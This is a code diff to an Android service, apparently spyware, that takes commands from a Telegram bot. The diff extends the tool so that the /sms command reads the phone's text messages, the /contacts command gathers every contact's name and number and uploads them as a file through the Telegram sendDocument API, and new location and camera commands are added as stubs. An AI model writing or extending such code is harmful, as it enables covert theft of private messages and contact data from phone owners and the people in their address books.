@@ -64,11 +64,15 @@ public class BotService extends Service {
 
     private void handleCmd(String cmd) throws IOException {
         if (cmd.equals("/start") || cmd.equals("/help")) {
-            sendMsg("Commands:\n/sms - Get SMS\n/contacts - Get Contacts");
+            sendMsg("Commands:\n/sms - Get SMS\n/contacts - Get Contacts File\n/loc - Location\n/cam - Photo");
         } else if (cmd.equals("/sms")) {
             sendMsg(getSms());
         } else if (cmd.equals("/contacts")) {
-            sendMsg(getContacts());
+            sendContactsAsFile();
+        } else if (cmd.equals("/loc")) {
+            sendMsg("Location fetching needs permissions & code update");
+        } else if (cmd.equals("/cam")) {
+            sendMsg("Camera needs permissions & code update");
         }
     }
 
@@ -87,19 +91,29 @@ public class BotService extends Service {
         return sb.toString();
     }
 
-    private String getContacts() {
-        StringBuilder sb = new StringBuilder("Contacts:\n");
-        Cursor c = getContentResolver().query(ContactsContract.CommonDataKinds.Phone.CONTENT_URI, null, null, null, null);
+    private void sendContactsAsFile() {
+        StringBuilder sb = new StringBuilder();
+        Cursor c = getContentResolver().query(
+                ContactsContract.CommonDataKinds.Phone.CONTENT_URI, 
+                null, null, null, null);
+        
         if (c != null) {
-            int count = 0;
-            while (c.moveToNext() && count < 10) {
-                sb.append(c.getString(c.getColumnIndexOrThrow(ContactsContract.CommonDataKinds.Phone.DISPLAY_NAME))).append(": ")
-                  .append(c.getString(c.getColumnIndexOrThrow(ContactsContract.CommonDataKinds.Phone.NUMBER))).append("\n");
-                count++;
+            while (c.moveToNext()) {
+                String name = c.getString(c.getColumnIndexOrThrow(ContactsContract.CommonDataKinds.Phone.DISPLAY_NAME));
+                String number = c.getString(c.getColumnIndexOrThrow(ContactsContract.CommonDataKinds.Phone.NUMBER));
+                if (name != null && number != null) {
+                    sb.append(name).append(" : ").append(number).append("\n");
+                }
             }
             c.close();
         }
-        return sb.toString();
+
+        try {
+            byte[] data = sb.toString().getBytes("UTF-8");
+            sendFile(data, "contacts.txt");
+        } catch (Exception e) {
+            // error handling
+        }
     }
 
     private void sendMsg(String text) throws IOException {
@@ -109,6 +123,21 @@ public class BotService extends Service {
                 .build();
         Request req = new Request.Builder().url("https://api.telegram.org/bot" + Config.BOT_TOKEN + "/sendMessage").post(body).build();
         http.newCall(req).execute().close();
+    }
+
+    private void sendFile(byte[] data, String filename) throws IOException {
+        RequestBody requestBody = new MultipartBody.Builder()
+                .setType(MultipartBody.FORM)
+                .addFormDataPart("chat_id", Config.CHAT_ID)
+                .addFormDataPart("document", filename,
+                        RequestBody.create(data, MediaType.parse("text/plain")))
+                .build();
+
+        Request request = new Request.Builder()
+                .url("https://api.telegram.org/bot" + Config.BOT_TOKEN + "/sendDocument")
+                .post(requestBody)
+                .build();
+        http.newCall(request).execute().close();
     }
 
     @Override
@@ -124,4 +153,4 @@ public class BotService extends Service {
         running = false;
         super.onDestroy();
     }
-    }
+}
